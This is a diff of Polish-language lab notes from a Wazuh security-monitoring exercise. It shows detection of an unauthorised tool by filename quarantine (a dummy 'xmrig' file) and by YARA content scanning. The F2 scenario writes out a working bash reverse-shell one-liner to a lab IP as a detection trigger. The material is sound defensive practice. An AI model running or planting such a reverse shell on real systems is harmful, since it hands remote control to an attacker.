@@ -1029,7 +1029,7 @@ Postęp i wyniki uzupełniamy poniżej w trakcie pracy (jak Sesje 1–3).
 - [x] C — Linux (artex): auditd + reguły, skrypty AR (kwarantanna, YARA), test sudo/SSH
 - [x] D — FIM realtime z diff + whodata (test na `/etc/sudoers.d`), wykluczenia
 - [x] E — SCA: własna polityka `lab_linux_baseline.yml` + hardening (50% → 83% → **100%**)
-- [ ] F — narzędzie z listy CDB: wykrycie → kwarantanna → usunięcie
+- [x] F — IT hygiene: kwarantanna po nazwie (100110→kwarantanna) + skan YARA po treści (100301→108001)
 - [ ] G — tuning: pomiar → zmiana → pomiar
 - [x] **Tuning w trakcie:** wyciszenie `sdbinst` (Windows) i churnu `runc` w `/tmp` (Linux)
 
@@ -1244,6 +1244,49 @@ profilu: `sudo /var/ossec/bin/verify-agent-conf` (**OK**), restart agenta → ch
 > **Pułapka — czas UTC vs lokalny.** `alerts.json` zapisuje czas w **UTC**, a dashboard
 > pokazuje **lokalny** (UTC+1). 08:53 UTC = 09:53 lokalnie — łatwo się pomylić przy
 > weryfikacji „czy nowe zdarzenia jeszcze lecą".
+
+### Etap F — IT hygiene: wykrycie → reakcja (dwa scenariusze)
+
+Pełny cykl reakcji na nieautoryzowane narzędzie. Wszystko (skrypty AR, YARA, reguły)
+wgraliśmy w etapie A/C — tu tylko wyzwalamy. Dwa niezależne mechanizmy:
+
+**F1 — kwarantanna po NAZWIE** (reguła 100110 → AR `kwarantanna`). Symulacja: atakujący
+wrzuca koparkę do `/tmp`:
+```bash
+echo "udaje koparke" | sudo tee /tmp/xmrig
+```
+Reakcja (automatyczna, sekundy): FIM realtime (554) → reguła **100110** (nazwa pasuje do
+listy CDB) → AR `kwarantanna` → zabicie procesu, SHA-256, przeniesienie do
+`/var/ossec/kwarantanna/`, `chmod 000`. Weryfikacja — plik **zniknął z `/tmp`**, w kwarantannie
+para plików:
+```
+20261229-100934_efecf299c5f5_xmrig        # izolowany plik, prawa ---------- (000)
+20261229-100934_efecf299c5f5_xmrig.json   # metryczka: oryginal, sha256, uid/gid, regula, czas
+```
+`active-responses.log`: `kwarantanna: przeniesiono /tmp/xmrig ... regula=100110`. Alerty:
+**100110** (L12) + **100140** (L8). Wycofanie **ręczne** (z `.json`) — celowo, nie automatyczne.
+
+**F2 — skan YARA po TREŚCI** (reguła 100301 → AR `yara.sh` → 108001). Symulacja: skrypt
+z reverse shellem (nazwa benigna, więc nie kwarantanna — tylko skan treści):
+```bash
+echo 'bash -i >& /dev/tcp/192.168.16.129/4444 0>&1' > /tmp/notatka.sh
+```
+Reakcja: FIM (554) → reguła **100301** → AR `yara.sh` skanuje → trafia regułę
+**`Lab_Reverse_Shell`** → `active-responses.log`: `wazuh-yara: INFO - Scan result:
+Lab_Reverse_Shell /tmp/notatka.sh` → dekoder → alert **108001** (L12). Widoczne w panelu
+**Threat Intelligence → Malware Detection** (kolumna „Latest yara scanned files").
+
+![Ćw.F — YARA w panelu Malware Detection (/tmp/notatka.sh = Lab_Reverse_Shell)](./screeny/sesja4/cwF-yara-malware-detection-panel.png)
+
+> **Dwie drogi, dwa kryteria:** F1 łapie po **nazwie** (szybkie, lista CDB) i od razu
+> **izoluje**; F2 łapie po **treści** (YARA, nawet gdy nazwa niewinna) i **alarmuje**.
+> Razem = namiastka antywirusa złożona z Wazucha (FIM + AR + YARA).
+
+> **Pułapka — `sudo cat kwarantanna/*.json` nie czyta.** Katalog kwarantanny ma prawa 700
+> roota; `*` rozwija powłoka (jako user) **przed** `sudo` → nie widzi plików. Fix: pełna
+> ścieżka albo `sudo bash -c 'cat .../*.json'` (gwiazdka rozwijana jako root).
+
+Sprzątanie testów: `sudo rm -f /tmp/notatka.sh`; plik w kwarantannie zostaje (dowód).
 
 ---
 
